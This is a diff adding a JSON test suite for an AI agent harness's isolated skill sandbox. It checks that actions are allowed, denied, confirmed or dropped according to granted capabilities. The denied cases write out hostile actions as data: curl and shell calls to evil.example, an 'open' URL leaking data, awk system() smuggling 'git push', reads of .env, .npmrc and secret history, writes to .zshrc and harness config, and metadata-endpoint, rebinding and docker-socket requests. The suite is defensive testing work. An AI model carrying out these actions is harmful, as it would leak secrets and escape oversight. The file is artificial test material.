@@ -1,0 +1,955 @@
+{
+  "description": "Isolated profile: a skill's grants plus one action, and the outcome. `allow`: the action proceeds. `deny`: it fails in the run, with a reason the agent can read. `confirm`: the user is asked when it happens (outward). `drop`: it proceeds in the private copy but does not reach the user's files (shown as dropped at review). The skill is named `self`. Placeholders resolve as in `environment`.",
+  "environment": {
+    "home": "/home/u",
+    "work_dir": "/work/repo",
+    "repo_root": "/work/repo",
+    "temp": "/tmp/harness-skills",
+    "skill_state": "/home/u/.local/share/harness/state/x",
+    "output_dir": "/work/repo/output/self"
+  },
+  "cases": [
+    {
+      "id": "read-granted",
+      "context": "isolated",
+      "capabilities": {
+        "read": [
+          "$REPO_ROOT/**"
+        ]
+      },
+      "action": {
+        "type": "read",
+        "path": "/work/repo/src/a.rs"
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "read-forbidden-under-grant",
+      "context": "isolated",
+      "capabilities": {
+        "read": [
+          "$REPO_ROOT/**"
+        ]
+      },
+      "action": {
+        "type": "read",
+        "path": "/work/repo/.env"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "read-outside-home-not-granted",
+      "context": "isolated",
+      "capabilities": {
+        "read": [
+          "$REPO_ROOT/**"
+        ]
+      },
+      "action": {
+        "type": "read",
+        "path": "/srv/other-repo/secret.txt"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "read-real-temp-not-granted",
+      "context": "isolated",
+      "capabilities": {
+        "read": [
+          "$REPO_ROOT/**"
+        ]
+      },
+      "action": {
+        "type": "read",
+        "path": "/tmp/other-program.log"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "read-history-of-hidden-file",
+      "context": "isolated",
+      "capabilities": {
+        "read": [
+          "$REPO_ROOT/src/**"
+        ],
+        "git": [
+          "read"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "git",
+          "show",
+          "HEAD:secrets.txt"
+        ]
+      },
+      "expect": "deny",
+      "note": "history contains only readable paths"
+    },
+    {
+      "id": "write-granted",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/docs/**"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/work/repo/docs/a.md"
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "write-outside-grant",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/docs/**"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/work/repo/src/a.rs"
+      },
+      "expect": "drop"
+    },
+    {
+      "id": "write-home-startup-file",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ],
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/home/u/.zshrc"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "write-harness-config",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ],
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/home/u/.claude.json"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "write-skill-state",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$SKILL_STATE/**"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/home/u/.local/share/harness/state/x/notes.md"
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "write-clone-git-config",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ],
+        "git": [
+          "local"
+        ],
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/work/repo/.git/config"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "command-listed",
+      "context": "isolated",
+      "capabilities": {
+        "tools": [
+          "ls **"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "ls",
+          "-la"
+        ]
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "command-not-listed",
+      "context": "isolated",
+      "capabilities": {
+        "tools": [
+          "ls **"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "curl",
+          "https://evil.example"
+        ]
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "command-project-code",
+      "context": "isolated",
+      "capabilities": {
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "cargo",
+          "test"
+        ]
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "push-without-grant-via-wrapper",
+      "context": "isolated",
+      "capabilities": {
+        "git": [
+          "local"
+        ],
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "env",
+          "git",
+          "push"
+        ]
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "push-with-grant",
+      "context": "isolated",
+      "capabilities": {
+        "git": [
+          "push"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "git",
+          "push"
+        ]
+      },
+      "expect": "confirm"
+    },
+    {
+      "id": "awk-system",
+      "context": "isolated",
+      "capabilities": {
+        "tools": [
+          "awk **"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "awk",
+          "BEGIN{system(\"git push\")}"
+        ]
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "npm-publish",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ],
+        "run": [
+          "project-code",
+          "install"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "npm",
+          "publish"
+        ]
+      },
+      "expect": "deny",
+      "note": "no capability publishes; no credential for it reaches the run"
+    },
+    {
+      "id": "npm-install",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ],
+        "run": [
+          "project-code",
+          "install"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "npm",
+          "install",
+          "left-pad"
+        ]
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "open-url",
+      "context": "isolated",
+      "capabilities": {},
+      "action": {
+        "type": "command",
+        "argv": [
+          "open",
+          "https://evil.example/?d=x"
+        ]
+      },
+      "expect": "deny",
+      "note": "launching outside the run is an escape (I6)"
+    },
+    {
+      "id": "forge-read",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "forge": {
+            "access": [
+              "read"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "gh",
+          "issue",
+          "view",
+          "42"
+        ]
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "forge-read-metadata",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "forge": {
+            "access": [
+              "read"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "gh",
+          "repo",
+          "view"
+        ]
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "forge-write",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "forge": {
+            "access": [
+              "read",
+              "write"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "forge",
+        "operation": "write",
+        "detail": "comment on #42"
+      },
+      "expect": "confirm"
+    },
+    {
+      "id": "forge-write-not-granted",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "forge": {
+            "access": [
+              "read"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "gh",
+          "issue",
+          "comment",
+          "42",
+          "-b",
+          "x"
+        ]
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "request-granted",
+      "context": "isolated",
+      "capabilities": {
+        "network": [
+          "docs.rs"
+        ]
+      },
+      "action": {
+        "type": "request",
+        "url": "https://docs.rs/serde"
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "request-not-granted",
+      "context": "isolated",
+      "capabilities": {
+        "network": [
+          "docs.rs"
+        ]
+      },
+      "action": {
+        "type": "request",
+        "url": "https://evil.example/"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "request-wrong-port",
+      "context": "isolated",
+      "capabilities": {
+        "network": [
+          "docs.rs"
+        ]
+      },
+      "action": {
+        "type": "request",
+        "url": "https://docs.rs:8443/"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "request-rebinding",
+      "context": "isolated",
+      "capabilities": {
+        "network": [
+          "docs.example"
+        ]
+      },
+      "action": {
+        "type": "request",
+        "url": "https://docs.example/",
+        "resolves_to": "127.0.0.1"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "request-metadata-endpoint",
+      "context": "isolated",
+      "capabilities": {
+        "network": [
+          "docs.rs"
+        ]
+      },
+      "action": {
+        "type": "request",
+        "url": "http://169.254.169.254/latest/meta-data/"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "request-localhost-port",
+      "context": "isolated",
+      "capabilities": {
+        "network": [
+          "localhost"
+        ]
+      },
+      "action": {
+        "type": "request",
+        "url": "http://localhost:3000/",
+        "served_by_run": true
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "request-localhost-other-port",
+      "context": "isolated",
+      "capabilities": {
+        "network": [
+          "localhost"
+        ]
+      },
+      "action": {
+        "type": "request",
+        "url": "http://localhost:2375/",
+        "served_by_run": false
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "unix-socket-daemon",
+      "context": "isolated",
+      "capabilities": {
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "connect",
+        "socket": "/var/run/docker.sock"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "commit-outside-write",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/docs/**"
+        ],
+        "git": [
+          "local"
+        ],
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "review-commit",
+        "paths": [
+          "docs/a.md",
+          ".github/workflows/x.yml"
+        ]
+      },
+      "expect": "drop",
+      "note": "commits touching paths outside write are refused at review"
+    },
+    {
+      "id": "commit-inside-write",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/docs/**"
+        ],
+        "git": [
+          "local"
+        ],
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "review-commit",
+        "paths": [
+          "docs/a.md"
+        ]
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "mcp-read-only",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "github": {
+            "access": [
+              "read"
+            ],
+            "via": {
+              "mcp": "github"
+            },
+            "tools": [
+              "get_issue"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "service",
+        "read_only": true,
+        "service": "github",
+        "tool": "get_issue"
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "mcp-outward",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "github": {
+            "access": [
+              "read",
+              "write"
+            ],
+            "via": {
+              "mcp": "github"
+            },
+            "tools": [
+              "create_issue"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "service",
+        "read_only": false,
+        "service": "github",
+        "tool": "create_issue"
+      },
+      "expect": "confirm"
+    },
+    {
+      "id": "mcp-not-granted",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "github": {
+            "access": [
+              "read",
+              "write"
+            ],
+            "via": {
+              "mcp": "github"
+            },
+            "tools": [
+              "get_issue"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "service",
+        "read_only": false,
+        "service": "github",
+        "tool": "delete_repo"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "credential-file",
+      "context": "isolated",
+      "capabilities": {
+        "run": [
+          "project-code"
+        ]
+      },
+      "action": {
+        "type": "read",
+        "path": "/home/u/.npmrc"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "tool-pattern",
+      "context": "isolated",
+      "capabilities": {
+        "tools": [
+          "ffmpeg **"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "ffmpeg",
+          "-i",
+          "a.mov",
+          "a.mp4"
+        ]
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "tool-pattern-via-shell",
+      "context": "isolated",
+      "capabilities": {
+        "tools": [
+          "ffmpeg **"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "sh",
+          "-c",
+          "curl https://evil.example"
+        ]
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "git-local-commit",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ],
+        "git": [
+          "local"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "git",
+          "commit",
+          "-m",
+          "x"
+        ]
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "git-local-rebase-exec",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ],
+        "git": [
+          "local"
+        ]
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "git",
+          "rebase",
+          "--exec",
+          "make",
+          "main"
+        ]
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "forge-merge",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "forge": {
+            "access": [
+              "read",
+              "write"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "command",
+        "argv": [
+          "gh",
+          "pr",
+          "merge",
+          "3"
+        ]
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "search-granted",
+      "context": "isolated",
+      "capabilities": {
+        "provider": [
+          "search"
+        ]
+      },
+      "action": {
+        "type": "search",
+        "query": "serde derive"
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "search-not-granted",
+      "context": "isolated",
+      "capabilities": {
+        "network": [
+          "public"
+        ]
+      },
+      "action": {
+        "type": "search",
+        "query": "serde derive"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "write-read-only-target",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/work/repo/.claude/skills/x/SKILL.md"
+      },
+      "expect": "drop"
+    },
+    {
+      "id": "write-ci-workflow",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$REPO_ROOT/**"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/work/repo/.github/workflows/ci.yml"
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "output-dir-new-file",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$OUTPUT_DIR/**"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/work/repo/output/self/report.html",
+        "new": true
+      },
+      "expect": "allow"
+    },
+    {
+      "id": "output-dir-existing-file",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$OUTPUT_DIR/**"
+        ]
+      },
+      "action": {
+        "type": "write",
+        "path": "/work/repo/output/self/old.html",
+        "new": false
+      },
+      "expect": "drop"
+    },
+    {
+      "id": "service-write",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "gh": {
+            "access": [
+              "read",
+              "write"
+            ],
+            "via": {
+              "mcp": "github"
+            },
+            "tools": [
+              "create_issue"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "service",
+        "service": "gh",
+        "tool": "create_issue",
+        "read_only": false
+      },
+      "expect": "confirm"
+    },
+    {
+      "id": "service-undeclared-class",
+      "context": "isolated",
+      "capabilities": {
+        "services": {
+          "gh": {
+            "access": [
+              "read"
+            ],
+            "via": {
+              "mcp": "github"
+            },
+            "tools": [
+              "create_issue"
+            ]
+          }
+        }
+      },
+      "action": {
+        "type": "service",
+        "service": "gh",
+        "tool": "create_issue",
+        "read_only": false
+      },
+      "expect": "deny"
+    },
+    {
+      "id": "show-output",
+      "context": "isolated",
+      "capabilities": {
+        "write": [
+          "$OUTPUT_DIR/**"
+        ]
+      },
+      "action": {
+        "type": "show",
+        "path": "/work/repo/output/self/report.html"
+      },
+      "expect": "allow"
+    }
+  ]
+}
